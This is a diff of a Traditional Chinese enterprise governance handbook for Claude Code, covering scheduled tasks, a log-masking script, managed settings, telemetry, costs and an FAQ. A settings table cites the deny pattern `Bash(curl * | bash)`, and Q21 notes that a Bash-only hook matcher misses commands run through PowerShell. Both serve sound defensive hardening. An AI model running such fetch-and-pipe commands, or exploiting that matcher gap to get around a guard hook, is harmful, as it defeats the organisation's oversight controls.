 除了 CI，Claude Code 還有三種排程方式，以及遠端操作本機 session 的 Remote Control。它們都是「沒有人盯著時 Claude 也在工作」，必須納入治理：
 
-| | 雲端 Routines | Desktop 排程任務 | `/loop` |
+⚠️ **v6.0 更正**：官方已把 Routines 改名為**雲端排程任務**（cloud scheduled tasks，v2.1.332 起；建立頁網址與部分介面仍出現舊名）。
+
+| | 雲端排程任務 | Desktop 排程任務 | `/loop` |
 | --- | --- | --- | --- |
 | 執行位置 | Anthropic 託管雲端（全新 clone） | 你的機器 | 你的機器（需 session 開著） |
 | 需要開機／開 session | 否／否 | 是／否 | 是／是 |
@@ -4534,12 +5746,12 @@ claude-review:
 | 最小間隔 | 1 小時 | 1 分鐘 | 1 分鐘 |
 | 建立方式 | Web、Desktop 或 CLI `/schedule` | Desktop App | `/loop 5m <提示>`、`/loop <提示>`（由 Claude 決定間隔） |
 
-`/loop` 的重點事實【官方】：固定間隔的任務 **7 天後自動到期**（避免被遺忘的迴圈永遠執行）；排程時間會加入抖動（每小時以上的任務最多延後 30 分鐘）；一個 session 最多 50 個排程；`.claude/loop.md`（或 `~/.claude/loop.md`）可自訂無參數 `/loop` 的預設提示，超過 25,000 bytes 會被截斷；**排程觸發時只會執行 Claude 被允許自行叫用的 skill**——`disable-model-invocation: true` 的 skill 會以純文字送出而不執行，這是保護有副作用 skill 的另一層機制；`CLAUDE_CODE_DISABLE_CRON=1` 可完全停用排程。
+`/loop` 的重點事實【官方】：週期性任務 ⚠️ **v6.0 更正**：建立後 **30 天**自動到期（v2.1.330 起；先前版本建立的任務維持 7 天）；排程時間會加入抖動（每小時以上的任務最多延後 30 分鐘）；一個 session 最多 50 個排程；`.claude/loop.md`（或 `~/.claude/loop.md`）可自訂無參數 `/loop` 的預設提示，超過 25,000 bytes 會被截斷；**排程觸發時只會執行 Claude 被允許自行叫用的 skill**——`disable-model-invocation: true` 的 skill 會以純文字送出而不執行，這是保護有副作用 skill 的另一層機制；`CLAUDE_CODE_DISABLE_CRON=1` 可完全停用排程。
 
 | 治理項目 | 建議 |
 | --- | --- |
-| 資料分級 | 雲端 Routines 會在雲端 clone repo——機密專案不得使用（第 20.5 節） |
-| 權限 | Routines 自主執行、不會詢問；只給完成任務所需的 connector 與 repo 權限；不得有部署能力 |
+| 資料分級 | 雲端排程任務會在雲端 clone repo——機密專案不得使用（第 20.5 節） |
+| 權限 | 雲端排程任務自主執行，且**以建立者個人的 GitHub 與 connector 身分**行動；只給完成任務所需的權限；不得有部署能力 |
 | 任務內容 | 排程任務的提示應只做「分析與開 issue／PR」，不直接合併、不直接改設定 |
 | 可見性 | 每個長期排程登記負責人與用途；每季檢視一次，刪除無主任務 |
 | 停用 | 高敏感環境可在 managed `env` 設 `CLAUDE_CODE_DISABLE_CRON=1` |
@@ -4569,6 +5781,23 @@ claude-review:
 
 > 🔍 **如何驗證**：白天先以 `/loop 1m /dependency-triage` 手動跑一輪，確認沒有出現詢問；隔天早上檢查 transcript 中是否有被拒絕的呼叫。
 
+#### 17.7.2 v6.0 新增：期限變成 30 天後的排程盤點
+
+🆕 **v6.0 新增**。`/loop` 期限由 7 天延長為 30 天，忘記關掉的排程會多跑四倍時間。建議登記表：
+
+```markdown
+| 排程 | 類型 | 負責人 | 用途 | 權限 | 到期 | 上次確認有用 |
+| --- | --- | --- | --- | --- | --- | --- |
+| 每週弱點分流 | GitHub Actions | @appsec | 開 issue | issues: write | 不到期 | 2026-12-21 |
+| 盯 release CI | /loop 30m | @dev-a | 回報失敗 | 唯讀 | 2027-01-15 | 2026-12-22 |
+```
+
+| ❌ 常見錯誤 | ✅ 正確做法 |
+| --- | --- |
+| 建立者離職，排程仍以其帳號執行 | 離職流程包含停用個人名下的雲端排程任務 |
+| 只看「有沒有執行」 | 看「上次的產出有沒有人用」；連續三次沒人處理就停用 |
+| 以為按 `Esc` 會停止固定間隔的 `/loop` | 明確請 Claude 取消該任務，再列出排程確認 |
+
 ### 17.8 供應鏈：Claude 的變更與一般變更走同一條建置鏈【建議】
 
 - **CI 重新建置**：Claude 在本機或 CI 中產生的建置產物不得直接發佈。
@@ -4586,10 +5815,13 @@ claude-review:
 | 成本控制 | 無上限 | `timeout-minutes`、`--max-turns`、`--max-budget-usd` | 檢查 workflow |
 | 舊旗標 | `--max-tokens` | `--max-budget-usd`、`--max-turns` | `claude --help` |
 | 憑證 | 長期 API key 存在 repo secret 且多 repo 共用 | OIDC federation | 檢查 secrets 清單 |
-| 排程任務 | 機密專案使用雲端 Routines；排程任務可直接合併或部署 | 依資料分級選擇；排程只做分析與開 issue／PR | 每季檢視排程清單與負責人 |
+| 排程任務 | 機密專案使用雲端排程任務；排程任務可直接合併或部署 | 依資料分級選擇；排程只做分析與開 issue／PR | 每季檢視排程清單與負責人 |
 | CI 結果判斷（v5.0） | 只看 exit code | 檢查 `subtype`、`is_error`、`permission_denials`（第 17.3.2 節） | 移除 allow 規則，job 應失敗 |
 | 排程的觸發者（v5.0） | bot 修改 workflow 後排程開始失敗 | 將該 bot 列入 `allowed_bots`（不要用 `*`） | Actions 記錄中的拒絕原因 |
 | 排程中的 skill（v5.0） | 排程執行 skill 卡在詢問 | `Skill(name)` 加入 allow | 早上檢查 transcript |
+| 結構化結果解析（v6.0） | 缺少 `structured_output` 時當成 0 個發現 | 先檢查 `is_error` 與欄位存在，否則失敗 | 刪除該欄位後重跑腳本，應 exit 1 |
+| Action 的唯讀指令（v6.0） | 加 `Bash(*)` 解決拒絕 | 只加實際被拒的唯讀指令 | `permission_denials` 為空，且 allow 清單沒有萬用授權 |
+| 長期排程（v6.0） | 沒有負責人與到期日 | 第 17.7.2 節登記表 | 每季逐列確認「上次有用」的日期 |
 
 ---
 
@@ -4826,16 +6058,18 @@ jobs:
 """在把日誌交給 Claude 之前遮罩個資與機密。
 
 用法：python3 mask_logs.py < app.log > app.masked.log
-遮罩：email、台灣身分證字號、手機號碼、信用卡號（Luhn 檢查）、JWT／Bearer token、IPv4 最後一段、密碼參數。
+遮罩：email、台灣身分證與新式居留證號、手機號碼、信用卡號（Luhn 檢查）、JWT／Bearer token、
+常見 API token 前綴、IPv4 最後一段、密碼參數。
 """
 import re
 import sys
 
 RULES = [
     (re.compile(r"\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\b"), "<EMAIL>"),
-    (re.compile(r"\b[A-Z][12]\d{8}\b"), "<TW_ID>"),
+    (re.compile(r"\b[A-Z][1289]\d{8}\b"), "<TW_ID>"),
     (re.compile(r"(?<!\d)09\d{2}-?\d{3}-?\d{3}(?!\d)"), "<MOBILE>"),
     (re.compile(r"\beyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\b"), "<JWT>"),
+    (re.compile(r"\b(?:sk-[A-Za-z0-9_-]{20,}|gh[pousr]_[A-Za-z0-9]{20,}|github_pat_\w{20,}|glpat-[\w-]{20,}|AKIA[A-Z0-9]{16})"), "<API_TOKEN>"),
     (re.compile(r"(?i)(bearer\s+)[A-Za-z0-9._~+/=-]{16,}"), r"\1<TOKEN>"),
     (re.compile(r"(?i)((?:password|passwd|pwd|secret|token|api_key)[\"']?\s*[=:]\s*[\"']?)[^\s\"'&,]+"), r"\1<REDACTED>"),
     (re.compile(r"\b(\d{1,3}\.\d{1,3}\.\d{1,3})\.\d{1,3}\b"), r"\1.x"),
@@ -4864,12 +6098,17 @@ def mask(line: str) -> str:
 
 if __name__ == "__main__":
     for raw in sys.stdin.buffer:
-        sys.stdout.write(mask(raw.decode("utf-8", errors="replace")))
+        # 以位元組輸出：Windows 的預設字碼頁會使中文變亂碼，或遇到 emoji 時中斷
+        sys.stdout.buffer.write(mask(raw.decode("utf-8", errors="replace")).encode("utf-8"))
 ```
 
 ```bash
 python3 mask_logs.py < app.log | claude -p "找出 ERROR 的主要模式、首次出現時間與可能的觸發條件，附代表性的行"
 ```
+
+⚠️ **v6.0 更正**（🧪 實測）：v5.0 的腳本有三個問題，上方已修正。(1) 在 Windows 以系統字碼頁輸出，中文變亂碼，**遇到 emoji 直接中斷**；(2) 單獨出現的 API token（前面沒有 `token=` 之類的字樣）**不會被遮罩**；(3) 漏掉 2021 年起的新式居留證號（第二碼為 8 或 9）。新版 13 個案例全數通過。
+
+> 📌 遮罩腳本只能降低風險，不能保證沒有遺漏。姓名與地址沒有固定樣式，本腳本**抓不到**，送出前仍要人工抽查。
 
 本手冊以含 email、卡號、身分證字號、手機、JWT、Bearer token、資料庫密碼的樣本日誌實測（附錄 F）。實測中發現的兩個問題已修正：初版卡號樣式會吃掉後面的空白、且把 13 位的一般計數值誤判為卡號——改用 **Luhn 檢查碼**驗證後解決。這個例子說明了為什麼遮罩規則本身也要測試。
 
@@ -5045,6 +6284,7 @@ promtool test rules order-alerts.test.yml    # 行為：給定的時間序列是
 | 緊急修補 | 直接在 production 執行 Claude 給的指令 | 第二人確認；修補走 PR 與 CI | 稽核紀錄（`audit_log.py`）與變更單 |
 | 告警規則 | 未經工具驗證 | `promtool check rules`＋`test rules` | CI 執行 promtool |
 | 改善項目 | 「加強注意」這類無機制的行動 | 每項對應一種機制與負責人 | G4 結案時逐項確認已完成 |
+| 遮罩腳本（v6.0） | 只以自己機器上的英文樣本測試 | 樣本包含中文、emoji、單獨出現的 token | 用**假的** token 樣本執行，輸出不得出現原值 |
 
 ---
 
@@ -5071,7 +6311,7 @@ promtool test rules order-alerts.test.yml    # 行為：給定的時間序列是
 ```json
 {
   "$schema": "https://json.schemastore.org/claude-code-settings.json",
-  "requiredMinimumVersion": "2.1.295",
+  "requiredMinimumVersion": "2.1.347",
   "autoUpdatesChannel": "stable",
   "forceLoginMethod": "claudeai",
   "permissions": {
@@ -5129,7 +6369,7 @@ promtool test rules order-alerts.test.yml    # 行為：給定的時間序列是
 
 | 設定 | 理由 |
 | --- | --- |
-| `requiredMinimumVersion` | 低於 2.1.295 拒絕啟動（含多項權限繞過修正與 `onFailure`）；🆕 v5.0 建議 2.1.325（第 20.2.1 節） |
+| `requiredMinimumVersion` | 低於此版本拒絕啟動；⚠️ v6.0 建議 2.1.347（理由見第 3.1.4 節；v4.0、v5.0 分別為 2.1.295、2.1.325） |
 | `permissions.deny` | 只放「單一指令即可判定」的紅線。⚠️ 像 `Bash(curl * \| bash)` 這種含管線的規則**不可靠**：複合指令會被拆成多段逐一比對，管線型樣式請交給 `guard_bash.py` 這類 hook |
 | `autoUpdatesChannel: "stable"` | 約晚一週、跳過重大回歸版本 |
 | `forceLoginMethod` | 只允許公司的 claude.ai 帳號登入（也可搭配 `forceLoginOrgUUID`） |
@@ -5186,7 +6426,7 @@ promtool test rules order-alerts.test.yml    # 行為：給定的時間序列是
 
 | 設定 | 理由 |
 | --- | --- |
-| `requiredMinimumVersion: "2.1.325"` | 包含第 3.1.3 節列出的權限與沙箱強化；先試點再全面提高 |
+| `requiredMinimumVersion: "2.1.325"` | v5.0 當時的建議；⚠️ v6.0 已提高到 2.1.347（第 3.1.4 節） |
 | `blockWritesOutsideWorkingDirectories` | 檔案工具在任何模式都不得寫出工作目錄 |
 | `sandbox.autoAllowBashIfSandboxed` | v2.1.325 起不再預設；不設會讓開發者每個指令都被詢問（摩擦過大 → shadow AI） |
 | `pluginConfigs…allowManagedModsOnly` | ⚠️ **v5.0 更正**：v4.0 下表把 `allowManagedModsOnly` 列為頂層設定鍵，實際上它是內建 guard（`cc-plugin-sec-default@builtin`）的選項，必須寫在 `pluginConfigs` 底下 |
@@ -5204,6 +6444,39 @@ promtool test rules order-alerts.test.yml    # 行為：給定的時間序列是
 | `policyHelper` | 2.1.323 起不吃使用者 env | 需要的變數放在 managed `env` |
 
 > 📌 server-managed settings（從 Anthropic API 取得）自 v2.1.316 起在 Team／Enterprise 登入時**直接套用、不再顯示核准提示**；無法驗證的本機副本會被拒絕。佈署後以第 20.1 節三步驟驗證。
+
+#### 20.2.2 v6.0 新增：治理鍵的收錄狀態與基線增補
+
+🆕 **v6.0 新增**。新治理鍵常常**先出現在 changelog，之後才寫進官方設定參考**。寫錯鍵名不會報錯，只會沒有效果，因此導入前要先分清楚「格式已有文件」與「只有名稱」：
+
+| 設定 | 版本 | 用途 | 官方 settings-reference |
+| --- | --- | --- | --- |
+| `sandbox.credentials` | 2.1.341 起預設生效 | 沙箱指令看不到常見憑證（第 5.6.3 節） | ✅ 已收錄 |
+| `deniedModels` | 2.1.283 | 新模型完成評估前先封鎖 | ✅ 已收錄 |
+| `disableDirectMcpSkills` | 2.1.353 | 不載入 MCP server 直接提供的 skill | ✅ 已收錄 |
+| `disableRemoteControl` | — | 關閉遠端控制 | ✅ 已收錄 |
+| `sandbox.allowManagedExcludedCommandsOnly` | 2.1.345 | 只有管理員能把指令排除在沙箱外 | ⏳ 只在 changelog |
+| `lockedEffortLevel` | 2.1.340 | 鎖定推理力度，控制成本 | ⏳ 只在 changelog |
+| `pluginRedirects` | 2.1.352 | 把 plugin 導向公司審查過的副本 | ⏳ 只在 changelog |
+| `permissions.webFetchAllowRulesSkipAsk` | 2.1.345 | 已允許的網站不再詢問 | ⏳ 只在 changelog |
+
+可以直接採用的增補（格式皆已收錄）：
+
+```json
+{
+  "requiredMinimumVersion": "2.1.347",
+  "disableDirectMcpSkills": true,
+  "disableRemoteControl": true
+}
+```
+
+❌ 看到 changelog 出現新鍵，就直接寫進全公司的 managed settings。
+
+✅ 先在**一台樣本機**做「違規測試」：嘗試一次該設定應阻擋的行為，確認被擋，再擴大佈署。
+
+> ⚠️ v2.1.345 起，managed 沙箱設定中的**無效值**會限制功能，甚至使 Claude Code 停止啟動。這是正確的 fail-closed 行為，但也代表一個拼字錯誤可能讓全公司無法開工——佈署一定要分批。
+>
+> 🔍 **如何驗證**：在 changelog 頁搜尋鍵名，再到 settings-reference 搜尋同一個鍵。只有前者有，就在導入清單標記「格式待確認」。
 
 ### 20.3 監控：OpenTelemetry【官方】
 
@@ -5239,6 +6512,30 @@ Claude Code 可匯出 metrics 與 events（logs）到任何 OTLP 相容的後端
 
 > 🔍 **如何驗證**：在測試機觸發一次被 deny 規則擋下的呼叫與一次被分類器擋下的呼叫，確認 collector 收到兩筆 `tool_decision`，且 `classifier_verdict` 只出現在後者。
 
+#### 20.3.2 v6.0 新增：OTel 欄位變更與「不看內容也能稽核」
+
+🆕 **v6.0 新增**
+
+| 變更 | 版本 | 行動 |
+| --- | --- | --- |
+| `OTEL_LOG_TOOL_NAMES` 記錄 MCP、skill、plugin 名稱，**不含**工具輸入 | 2.1.352 | 建議開啟：知道「用了什麼」，又不蒐集內容 |
+| `canonical_model` 在所有 Provider 使用同一名稱 | 2.1.345 | 模型報表改用此欄位分組 |
+| `OTEL_LOG_SYSTEM_PROMPTS`（預設關閉） | 2.1.346 | 維持關閉；自訂系統提示可能含內部資訊 |
+| 回應紀錄開啟時，新增 `assistant_response` 事件 | 2.1.332 | 遮罩規則要涵蓋新事件 |
+| Desktop 的 `service.name` 變為 `claude-code-desktop` | 2.1.332 | ⚠️ 以 `claude-code` 篩選的儀表板會**漏掉 Desktop 使用者** |
+
+```json
+{
+  "env": {
+    "OTEL_LOG_TOOL_NAMES": "1",
+    "OTEL_LOG_USER_PROMPTS": "0",
+    "OTEL_LOG_TOOL_CONTENT": "0"
+  }
+}
+```
+
+> 🔍 **如何驗證**：在後端列出最近 7 天出現過的 `service.name`，應同時看到 CLI 與 Desktop。再送出一個含**假身分證字號**的提示，搜尋後端，應該找不到該字串。
+
 ### 20.4 稽核軌跡設計【建議】
 
 | 問題 | 資料來源 | 保存 |
@@ -5257,7 +6554,7 @@ Claude Code 可匯出 metrics 與 events（logs）到任何 OTLP 相容的後端
 | 資料分級 | 允許的 surface | 額外條件 |
 | --- | --- | --- |
 | 公開／內部 | 全部 | — |
-| 機密 | 本機 CLI／IDE／Desktop 本機 session | 商用方案；沙箱開啟；禁用雲端 session、Routines、ultrareview |
+| 機密 | 本機 CLI／IDE／Desktop 本機 session | 商用方案；沙箱開啟；禁用雲端 session、雲端排程任務（原 Routines）、ultrareview、Claude Ship 託管服務 |
 | 高度機密／受法規管制 | 本機 CLI，經第三方雲（Bedrock／Vertex／Foundry）或 ZDR | `allowedProviders`、HIPAA 配置（如適用）；`autoMemoryEnabled: false` |
 | 個資原始資料 | **不送入任何 AI 服務** | 以遮罩資料或合成資料替代（第 19.2 節） |
 
@@ -5294,6 +6591,8 @@ everything-claude-code 的安全指南提醒：**hooks 會執行 shell、MCP ser
 | Mods 治理鍵（v5.0） | `"allowManagedModsOnly": true` 寫在頂層 | 寫在 `pluginConfigs["cc-plugin-sec-default@builtin"].options` | 以 `--plugin-dir` 載入測試 mod，其 hook 不應執行 |
 | OTel 告警（v5.0） | 仍以 `safety_event` 建立告警 | 改用 `tool_decision`（v2.1.312 起不再送出 `safety_event`） | 觸發一次拒絕，確認收到事件 |
 | Code Mode（v5.0） | 未評估就讓開發者自行開啟 | 試點前以 managed `env` 封鎖 | 開發機啟動時不出現 Code Mode 字樣 |
+| 新治理鍵（v6.0） | 鍵名只出自 changelog 就全面佈署 | 確認收錄狀態；樣本機做違規測試 | settings-reference 搜尋鍵名；測試紀錄 |
+| OTel 儀表板（v6.0） | 只篩選 `service.name = claude-code` | 同時納入 `claude-code-desktop` | 比對儀表板人數與授權人數 |
 
 ---
 
@@ -5305,6 +6604,8 @@ Claude Code 的成本主要由 **token 用量 × 模型單價** 決定，另有�
 
 | 模型 | 單價（輸入／輸出） | 備註 |
 | --- | --- | --- |
+| Opus 5.6 | US$4／US$20 | 🆕 v6.0：1M context；v2.1.354 起為多數方案的預設 Opus（Enterprise 例外，見第 1.5.4 節） |
+| Sonnet 5.6 | US$2／US$10 | 🆕 v6.0：1M context；v2.1.354 起為多數方案的預設 Sonnet |
 | Sonnet 5.5 | US$2／US$10 | cache 讀取 US$0.10（v2.1.296 起） |
 | Haiku 5.5 | US$0.10／US$0.50 | 1M context |
 | Fable 5.2 | US$8／US$40 | 🆕 v5.0：1M context；cache 讀取 US$0.20（v2.1.321） |
@@ -5369,6 +6670,31 @@ Claude Code 的成本主要由 **token 用量 × 模型單價** 決定，另有�
 | Code Review 依審查等級計費 | 2.1.304 | 低風險 repo 用 Quick（第 15.4.1 節） |
 | `/usage` 對 max effort、workflows、常駐 context、大型工具結果提出警告 | 2.1.299 | 納入月度成本檢討 |
 
+#### 21.3.3 v6.0 新增：用一條算式估算 Claude Ship 的月成本
+
+🆕 **v6.0 新增**。Claude Ship 以 usage credits 計費且沒有預設支出上限，啟用前一定要先算：
+
+```text
+月成本 ≈ 每次平均成本 × 每月 PR 數 × 每個 PR 的審查次數
+```
+
+「每次平均成本」請用自己試點期間後台顯示的數字。下表的 US$1.50 是**為了示範計算而假設的數字**，不是官方報價：
+
+| 觸發方式 | 每 PR 審查次數 | 每月 400 個 PR 的估算 |
+| --- | --- | --- |
+| Once after PR creation | 1 | 1.50 × 400 × 1 = US$600 |
+| After every push（平均 6 次 push） | 6 | 1.50 × 400 × 6 = **US$3,600** |
+
+同樣的 PR 數，只因一個觸發選項就差六倍。
+
+| ❌ 常見錯誤 | ✅ 正確做法 |
+| --- | --- |
+| 先全 repo 啟用，月底再看帳單 | 先設每月支出上限，再啟用 2–3 個 repo |
+| 只算 Code Review | Approvals 分類器與 PR Steward 的每次執行也會計費 |
+| 引用別人文章的單次成本 | 用自己 repo 的平均值，每月重算 |
+
+> 🔍 **如何驗證**：試點兩週後，以實際花費回推每次平均成本，與估算值差距超過 30% 就重新檢視觸發方式。
+
 ### 21.4 效能：讓 Claude 更快完成工作【官方／建議】
 
 | 情境 | 做法 |
@@ -5387,6 +6713,7 @@ Claude Code 的成本主要由 **token 用量 × 模型單價** 決定，另有�
 | CI 成本控制 | 使用不存在的 `--max-tokens` | `--max-budget-usd`、`--max-turns` | `claude --help`；CI log |
 | 模型政策 | 全員預設 `opus` | 依任務選模型；subagent 用較低階模型 | OTel 模型組合報表 |
 | KPI | 以 token 用量或「AI 產生行數」當績效 | 每合併 PR 成本、交付與品質指標 | 檢視 KPI 定義 |
+| Claude Ship 預算（v6.0） | 沒有設定上限就啟用 | 先算、先設上限、小範圍試點 | 後台支出上限截圖；兩週後的實際值 |
 | Opus 4.8 fast mode（v5.0） | 11/30 後仍使用 | 改用 Opus 5.5 或關閉 fast mode | `/fast` 對話框的模型名稱 |
 
 ---
@@ -5508,6 +6835,18 @@ curl -sS https://code.claude.com/docs/en/changelog.md \
 ```
 
 > 🔍 **如何驗證**：把篩出的條目逐一對照團隊的 managed settings、CI workflow 與排程清單，決定「調整政策」「公告」「無影響」三者之一，並記錄在版本升級紀錄中。
+
+🆕 **v6.0 補充**：v2.1.326～357 的實例——同一張檢核表仍然有效：
+
+| 類型 | 實例 | 對應章節 |
+| --- | --- | --- |
+| 預設值反轉 | 2.1.341：沙箱預設隱藏憑證；2.1.354：預設模型改變 | 5.6.3、1.5.4 |
+| 既有自動化被拒 | 2.1.347：Action 與 SDK 的唯讀指令需授權 | 17.4.6 |
+| 數量上限改變 | 2.1.330：排程 7 → 30 天；2.1.349：subagent 20 → 64 | 17.7.2、7.4.2 |
+| 指令改名 | 2.1.345：`/release-notes` → `/changelog` | 6.5 |
+| **預告**的改變 | 2026-11-30 後：managed marketplace 預設自動更新；2027-02-16：見第 5.2.4 節 | 10.5.2、5.2.4 |
+
+> 🎯 最後一類最容易漏掉：它寫在今天的 changelog，卻在幾個月後才生效。請把日期**直接登記到團隊行事曆**，不要只放在會議紀錄。
 
 ### 22.7 本章審查與驗證清單
 
@@ -5676,6 +7015,22 @@ flowchart TB
 | 9 | **最小可執行驗證** | 對任何「這樣就可以」的說法，要求一個能在 5 分鐘內執行的驗證指令 |
 | 10 | **注意過度自信的措辭** | 「一定」「完全」「所有情況」通常是需要追問的訊號 |
 
+#### 24.4.1 v6.0 新增：用本手冊自己的錯誤練習
+
+🆕 **v6.0 新增**。以下都是 v5.0 真實存在、在 v6.0 查證時才發現的錯誤。遮住右欄，先想想你會怎麼發現它：
+
+| v5.0 的內容 | 當時為什麼沒發現 | 用哪一層抓到 |
+| --- | --- | --- |
+| hook 掛在 `"matcher": "Bash"`，69 個測試全過 | 測試直接把 JSON 餵給腳本，**沒測 hook 是否會被觸發** | L3：在真實 session 改用 PowerShell 工具 |
+| CI 腳本在缺少結果欄位時印出「0 項發現」 | 只測「有結果」的情況 | L3：餵入缺欄位的 JSON |
+| 日誌遮罩在 Windows 遇到 emoji 中斷 | 樣本只有英文與中文 | L3：加入 emoji 與單獨的 token |
+| SSDF 新增實務寫成 PW.10 | 引用二手摘要 | L2：打開 NIST 原始 PDF，實際為 PS.4 |
+| 本機 `/code-review` 不讀 `REVIEW.md` | 撰寫時正確，後來版本改變 | L2：逐條比對 changelog |
+
+共同的教訓：**測試通過，只證明你測過的東西沒問題**。審查測試時，先問「這組測試**沒有**測什麼」。
+
+> 🔍 **練習**：挑一個你最信任的安全控制，寫出三個「它可能完全沒有執行」的原因，再逐一設計測試。
+
 ### 24.5 審查紅旗清單【建議】
 
 看到下列任一情況，就應提高審查層級（例如加一位審查者或要求補證據）：
@@ -5710,7 +7065,7 @@ flowchart TB
 | L3 | Hook 腳本以 69 個案例測試（含故障輸入）；RTM 檢查器以缺來源、缺測試、測試方法被刪除的資料測試；日誌遮罩以含各類個資的樣本測試；告警規則以 promtool 單元測試；PIT mutation testing |
 | L4 | 逐章以「讀者能否照做、是否有過時說法」審閱；修正紀錄見附錄 E |
 
-完整結果與尚未能驗證的項目見附錄 F。
+完整結果與尚未能驗證的項目見附錄 F；v6.0 重做的項目、結果與未實測清單見附錄 H。
 
 ### 24.8 本章審查與驗證清單
 
@@ -5738,7 +7093,7 @@ CLAUDE.md 是以 user message 形式送達的 context，官方明言沒有嚴格
 
 ### Q3：預設的權限模式到底是什麼？
 
-v2.1.283／2.1.284 起，終端機與 VS Code 的互動 session 在所有方案與 Provider 上預設以 **auto mode** 起始（分類器逐一審查動作）；`claude -p` 依是否抓取 feature flag 而不同。**不要依賴預設**：組織以 managed settings 明確設定，CI 一律明確傳 `--permission-mode`（第 5.2 節）。
+v2.1.283／2.1.284 起，終端機與 VS Code 的互動 session 在所有方案與 Provider 上預設以 **auto mode** 起始（分類器逐一審查動作）；⚠️ v6.0 更正：`claude -p` 自 v2.1.302 起一律從 **Manual** 開始（第 5.2.2 節）。**不要依賴預設**：組織以 managed settings 明確設定，CI 一律明確傳 `--permission-mode`（第 5.2 節）。
 
 ### Q4：CI 中該用哪個權限模式？
 
@@ -5760,7 +7115,7 @@ v2.1.283／2.1.284 起，終端機與 VS Code 的互動 session 在所有方案�
 
 ### Q7：Subagent 和 Agent Teams 差在哪？
 
-Subagent 在主 session 內委派，獨立 context、結果回傳主對話，可背景平行（預設上限 20 個）；Agent Teams 是多個獨立 session，有共享任務清單與互傳訊息，適合大型可切分的工作，但成本與協調負擔較高（第 7.5、7.6 節）。多數 SSDLC 需求用 subagent（尤其 fresh-context reviewer）就足夠。
+Subagent 在主 session 內委派，獨立 context、結果回傳主對話，可背景平行（v2.1.349 起預設上限 64 個，記憶體 4 GB 以下為 32 個）；Agent Teams 是多個獨立 session，有共享任務清單與互傳訊息，適合大型可切分的工作，但成本與協調負擔較高（第 7.5、7.6 節）。多數 SSDLC 需求用 subagent（尤其 fresh-context reviewer）就足夠。
 
 ### Q8：Auto Memory 會不會把公司機密帶到別的地方？
 
@@ -5768,7 +7123,7 @@ Auto Memory 是**機器本地的明文檔案**（`~/.claude/projects/<project>/m
 
 ### Q9：AI 審查（Code Review、`/code-review`）可以取代人工審查嗎？
 
-不行。官方 Code Review 服務本身就設計成 check run 永遠 neutral、不擋合併，由人決定如何處理發現。AI 審查是第 2 層、人工審查是第 4 層，高風險變更需 2 位人類審查者（第 15 章）。
+不行。官方 Code Review 服務本身就設計成 check run 為 neutral、不擋合併，由人決定如何處理發現（能擋合併的是另一個服務 Claude Approvals，且仍應要求作者以外的人核准，見第 15.3.4 節）。AI 審查是第 2 層、人工審查是第 4 層，高風險變更需 2 位人類審查者（第 15 章）。
 
 ### Q10：要怎麼知道 AI 產生的測試是有效的？
 
@@ -5788,7 +7143,7 @@ Auto Memory 是**機器本地的明文檔案**（`~/.claude/projects/<project>/m
 
 ### Q14：要選 `/loop`、Desktop 排程還是雲端 Routines？
 
-需要本機檔案與工具 → `/loop`（session 內短期輪詢）或 Desktop 排程任務（本機長期）；不需要本機、要長期無人值守 → 雲端 Routines（`/schedule`，最小間隔 1 小時，repo 會在雲端執行，需符合資料分級）。
+需要本機檔案與工具 → `/loop`（session 內短期輪詢）或 Desktop 排程任務（本機長期）；不需要本機、要長期無人值守 → 雲端排程任務（原名 Routines；`/schedule`，最小間隔 1 小時，repo 會在雲端執行，需符合資料分級）。
 
 ### Q15：升級到 v2.1.325 後，為什麼沙箱裡每個指令都要我核准？
 
@@ -5800,11 +7155,27 @@ v2.1.302 起 `claude -p` 一律從 Manual 開始，需要核准的呼叫被拒�
 
 ### Q17：everything-claude-code 該裝 release 還是追 main？
 
-查證日最新 release 為 v2.2.3，`main` 已多出上千個未發版的 commit。企業應釘選 release tag、內部 fork 後只挑需要的元件；main 上的關鍵修正由 appsec 審查後 cherry-pick（第 10.6.1 節）。
+查證日（2026-12-24）最新 release 仍為 v2.2.3，`main` 已多出 2,929 個未發版的 commit。企業應釘選 release tag、內部 fork 後只挑需要的元件；main 上的關鍵修正由 appsec 審查後 cherry-pick（第 10.6.1 節）。
 
 ### Q18：Windows 上的 hook 拒絕訊息是亂碼怎麼辦？
 
 Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UTF-8 讀取。在 hook 腳本 `import sys` 之後加上 `sys.stdout.reconfigure(encoding="utf-8")` 與 `sys.stderr.reconfigure(encoding="utf-8")`（第 8.8.2 節）。
+
+### Q19：`/code-review` 說沒有發現，我可以直接核准嗎？
+
+不可以。較新的模型在多數等級**預設隱藏** nit 與既有問題，而且它不知道業務需求。先以 `--include-nits --include-pre-existing` 看完整結果，再執行 `check_pr_risk.py` 逐項確認，最後仍要由作者以外的人核准（第 15.3.2、15.6.1 節）。
+
+### Q20：升級後，沙箱裡的 `aws`、`gh` 或 `git push` 突然說沒有登入？
+
+v2.1.341 起沙箱預設隱藏常見憑證，這是保護，不是故障。不要關閉整個沙箱；把需要憑證的步驟移到 Claude 之外執行，或依第 5.6.3 節只放行確實需要的項目。
+
+### Q21：Windows 上已經有守門 hook，為什麼危險指令還是執行了？
+
+先檢查 `matcher`。只寫 `Bash` 時，透過 `PowerShell` 工具執行的指令不會觸發 hook。改成 `Bash|PowerShell`，再依第 8.3.1 節以探測指令確認 hook 真的會執行。
+
+### Q22：可以啟用 Claude Approvals 讓 AI 核准低風險 PR 嗎？
+
+先不要。以 `mode: observe` 觀察至少兩週，並確認政策排除 PR 作者、每個檔案都有規則涵蓋、未覆蓋的情況不會被當成通過（第 15.3.4 節）。即使之後開放，也只限低風險路徑，並持續抽樣複核。
 
 ---
 
@@ -5814,7 +7185,9 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 
 - [ ] 採購商用方案；資料分級與 surface 對照已核准（第 20.5 節）
 - [ ] managed settings 佈署於正確路徑，樣本機 `/status` 顯示 Enterprise managed settings
-- [ ] `requiredMinimumVersion` ≥ 2.1.325（v5.0；試點後提高）；`autoUpdatesChannel` 已決定
+- [ ] `requiredMinimumVersion` ≥ 2.1.347（v6.0；試點後提高）；`autoUpdatesChannel` 已決定
+- [ ] （v6.0）2026-11-30 後 marketplace 自動更新與 2027-02-16 的變更已登記行事曆並指定負責人
+- [ ] （v6.0）GitHub push protection 與遠端分支保護已啟用，不依賴本機 hook
